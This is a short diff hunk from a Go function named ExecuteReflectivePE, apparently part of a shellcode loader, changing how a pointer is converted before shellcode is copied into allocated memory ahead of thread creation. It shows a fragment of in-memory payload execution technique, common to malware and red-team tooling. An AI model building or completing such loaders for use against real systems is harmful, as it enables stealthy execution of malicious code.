@@ -30,7 +30,7 @@ func ExecuteReflectivePE(shellcode []byte) error {
 
 	// Copy shellcode to allocated memory
 	// Using a pointer-safe slice conversion
-	dst := unsafe.Slice((*byte)(unsafe.Pointer(addr)), len(shellcode))
+	dst := unsafe.Slice(*(**byte)(unsafe.Pointer(&addr)), len(shellcode))
 	copy(dst, shellcode)
 
 	// Create thread to execute shellcode
